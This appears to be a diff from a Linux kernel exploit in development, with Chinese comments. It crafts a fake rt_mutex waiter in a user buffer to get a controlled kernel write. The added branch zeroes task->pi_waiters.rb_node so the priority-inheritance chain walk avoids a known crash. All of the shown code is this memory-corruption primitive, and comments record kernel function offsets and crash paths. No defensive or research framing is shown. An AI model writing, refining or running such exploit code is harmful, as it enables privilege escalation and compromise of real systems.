@@ -2773,7 +2773,14 @@ static void stamp_waiter(void)
                 ? (uint64_t)strtoull(getenv("G12_SENTINEL"), NULL, 0)   /* ★A582: 唯一哨兵，自证落地 */
                 : 0;      /* waiter.rb_right = 0（内核只读用户缓冲，不回写 family） */
             *(uint64_t *)(buf + 0x90) = _tgt;   /* waiter.rb_left = 写目标 */
-            if (getenv("G12_NULL_PBO")) {   /* ★A606: leaf-zero 写 0 到 task->pi_blocked_on(0x8F8)
+            if (getenv("G12_PIW_EMPTY")) {   /* ★A609: leaf-zero 写 0 到 task->pi_waiters.rb_node(0x8E0)
+                                              * ⇒ chain+0x5dc 的 insert 走空树分支（会显式清零 node->pc，
+                                              *   不触发 rb_insert_color_cached+0x44 的 [0+8] 崩溃）。 */
+                *(uint64_t *)(buf + 0x80) = 0;
+                *(uint64_t *)(buf + 0x90) = (uint64_t)g_task + 0x8e0ULL;
+                { char _cb7[128]; snprintf(_cb7, sizeof _cb7, "piw-empty tgt=%llx pc=0",
+                    (unsigned long long)((uint64_t)g_task + 0x8e0ULL)); mark(_cb7); }
+            } else if (getenv("G12_NULL_PBO")) {   /* ★A606: leaf-zero 写 0 到 task->pi_blocked_on(0x8F8)
                                              * pc=0 ⇒ rb_erase_cached 走 +0x128 干净返回；
                                              * 写进去的 0 正好清掉悬垂指针 ⇒ chain 在 +0x608 看到 NULL、
                                              * next_lock=0 ⇒ 从 +0x648 干净退出。 */
